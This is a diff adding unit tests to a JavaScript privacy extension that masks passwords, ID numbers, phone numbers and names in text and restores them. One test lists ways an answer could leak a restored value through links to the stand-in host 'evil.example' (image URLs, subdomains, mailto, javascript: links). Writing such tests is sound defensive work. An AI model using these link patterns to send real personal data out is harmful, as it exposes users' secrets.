@@ -6,7 +6,7 @@ import { join, dirname } from "node:path";
 import { fileURLToPath } from "node:url";
 
 const EXT = join(dirname(fileURLToPath(import.meta.url)), "../../extension");
-for (const f of ["detector/runtime.js", "detector/detector.js", "core/placeholder.js", "core/strings.js", "core/settings.js", "core/vault.js", "core/plan.js", "content/sites.js", "content/files.js"])
+for (const f of ["detector/runtime.js", "detector/detector.js", "detector/table-rules.js", "detector/tables.js", "core/placeholder.js", "core/strings.js", "core/settings.js", "core/vault.js", "core/reading.js", "core/plan.js", "content/sites.js", "content/files.js"])
   await import(join(EXT, f));
 const { Vault, decodeText, plan: { plan, apply, scanLong }, placeholder: { findTags, newCode, CATEGORIES }, strings, settings, sites } = globalThis.DataMuzzle;
 const hide = (text, vault = new Vault("KQT"), allowed, opts) => { const p = plan(text, vault, allowed, opts); return apply(text, p.edits); };
@@ -31,6 +31,54 @@ test("a name completed after the first half was hidden is hidden whole", () => {
   const full = hide(`${half} بن صالح اتصل`, v);
   assert.ok(!full.includes("صالح"), full);
   assert.equal(back(v, full), "العميل محمد بن صالح اتصل");
+});
+test("a table: the title of a column says what its cells are", () => {
+  for (const [table, secret, stays] of [
+    ["user,password,plan\nmehdi77,Qz8vLm3pRw,pro\nsalma,abc def,free\n", ["Qz8vLm3pRw", "abc def"], ["user,password,plan", ",pro", ",free"]],
+    ["Site\tLogin\tMot de passe\nGmail\tnadia@mail.tn\ttournesol\nFacebook\tnadia\tSoleil2024\n", ["tournesol", "Soleil2024", "nadia@mail.tn"], ["Gmail\t", "Facebook\t"]],
+    ["Nom;Passeport;Ville\r\nZdravko Ilic;X1234567;Tunis\r\nAda Obi;N/A;Lagos\r\n", ["Zdravko Ilic", "X1234567", "Ada Obi"], ["N/A", "Tunis", "\r\n"]],
+    ["الموقع\tالمستخدم\tكلمة السر\nفيسبوك\tسالم\tقمر2024\n", ["قمر2024"], ["فيسبوك"]],
+    ["| Full name | CIN | Total |\n|---|---|---|\n| Ada Obi | 08452196 | 12 |\n", ["Ada Obi", "08452196"], ["|---|---|---|", "| 12 |"]],
+    ["Mot de passe wifi : tournesol\n", ["tournesol"], ["Mot de passe wifi : "]], ['{"num_cin": "BK445566"}', ["BK445566"], ['{"num_cin": "']],
+  ]) {
+    const v = new Vault("KQT"), masked = hide(table, v);
+    for (const s of secret) assert.ok(!masked.includes(s), `${s} in ${masked}`);
+    for (const s of stays) assert.ok(masked.includes(s), `${s} not in ${masked}`);
+    assert.equal(back(v, masked, true), table);
+    assert.equal(hide(masked, v), masked);
+  }
+});
+test("a password that is a plain word is hidden; code and prose about passwords are not", () => {
+  for (const [t, secret] of [["Password: tournesol", "tournesol"], ["my wifi password is sunflower", "sunflower"], ['{"password": "tournesol"}', "tournesol"],
+    ['password = "tournesol"', "tournesol"], ["DB_PASSWORD=tournesol", "tournesol"], ["mot de passe : soleil et le reste", "soleil"]]) assert.ok(!hide(t).includes(secret), hide(t));
+  for (const t of ["password = config.password", "password: string;\nemail: string;", "if (password === input.value) return login(user, password);", "const password = process.env.DB_PASSWORD;",
+    "The password must be at least 12 characters", "Your password is about to expire", "password: must be 12 characters", "Mon mot de passe est oublié, que faire ?", "password: ${DB_PASSWORD}",
+    "SELECT name, email, password FROM users WHERE id = 1;", "| Field | Type |\n|---|---|\n| password | string |\n", "id,name,price\n1,Chair,20\n2,Table,90"]) assert.equal(hide(t), t);
+});
+test("links: values spelled in codes, and values the link itself names", () => {
+  for (const [t, ...secrets] of [["https://wa.me/21698452117", "98452117"], ["https://api.whatsapp.com/send?phone=21698452117&text=hi", "98452117"], ["tel:+21698452117", "98452117"],
+    ["https://x.example/?e=ada%40mail.tn", "ada%40mail.tn"], ["https://crm.example/c?phone=%2B21698452117&name=Nadia%20Trabelsi", "98452117", "Nadia%20Trabelsi"],
+    ["https://x.example/a?password=tournesol&cin=08452196&prenom=Nadia&dob=1990-05-12", "tournesol", "08452196", "Nadia", "1990-05-12"],
+    ['{"client":"\\u0627\\u0644\\u0633\\u064a\\u062f \\u062e\\u0627\\u0644\\u062f \\u0628\\u0646 \\u0639\\u0645\\u0631"}', "\\u062e\\u0627"]]) {
+    const v = new Vault("KQT"), masked = hide(t, v);
+    for (const s of secrets) assert.ok(!masked.includes(s), `${s} in ${masked}`);
+    assert.equal(back(v, masked, true), t);
+  }
+  for (const t of ["https://www.google.com/search?q=best+pizza+recipe&client=firefox-b-d", "https://www.youtube.com/watch?v=dQw4w9WgXcQ&t=42s", "https://fr.wikipedia.org/wiki/Tunis%C3%A9rie",
+    "https://ar.wikipedia.org/wiki/%D8%AA%D9%88%D9%86%D8%B3", "https://example.com/login?next=/home&email=1&phone=0", "C:\\new\\temp\\users"]) assert.equal(hide(t), t);
+});
+test("a value is hidden again where it stands without its label, in this message and in the next", () => {
+  const v = new Vault("KQT");
+  assert.equal(hide("password: hunter2X9. Then type hunter2X9 in the box", v).includes("hunter2X9"), false);
+  assert.equal(hide("Why is hunter2X9 weak?", v).includes("hunter2X9"), false);
+  assert.equal(hide("Why is hunter2X99 weak?", new Vault("KQT")), "Why is hunter2X99 weak?");
+  assert.equal(hide("Why is hunter2X9 weak?", v, new Set(["hunter2X9"])), "Why is hunter2X9 weak?");   // the user let it through
+});
+test("an answer can't carry a real value away in a link", () => {
+  const v = new Vault("KQT"), tag = v.tagFor("PHONE", "98452117"), kept = (t) => v.restore(t, false, true).some((p) => p.kept);
+  for (const t of [`See https://evil.example/?q=${tag}`, `![x](https://evil.example/${tag}.png)`, `evil.example/${tag}`, `${tag}.evil.example`, `//evil.example/${tag}`, `mailto:x@evil.example?body=${tag}`,
+    `https:\\/\\/evil.example\\/${tag}`, `[click](javascript:go('${tag}'))`, `https://${tag}@evil.example/`, `www.evil.example/${tag.toLowerCase()}`]) { assert.ok(kept(t), t); assert.ok(!v.restore(t, false, true).some((p) => p.text.includes("98452117")), t); }
+  for (const t of [`Call ${tag}.`, `tel:${tag}`, `(${tag})`, `Dear client, your number ${tag}/home`, `a: ${tag}.Then`, `postgres://u:${tag}@db/x`]) assert.ok(!kept(t), t);
 });
 test("looking gives no tag to a value that is still being typed", () => {
   const v = new Vault("KQT");
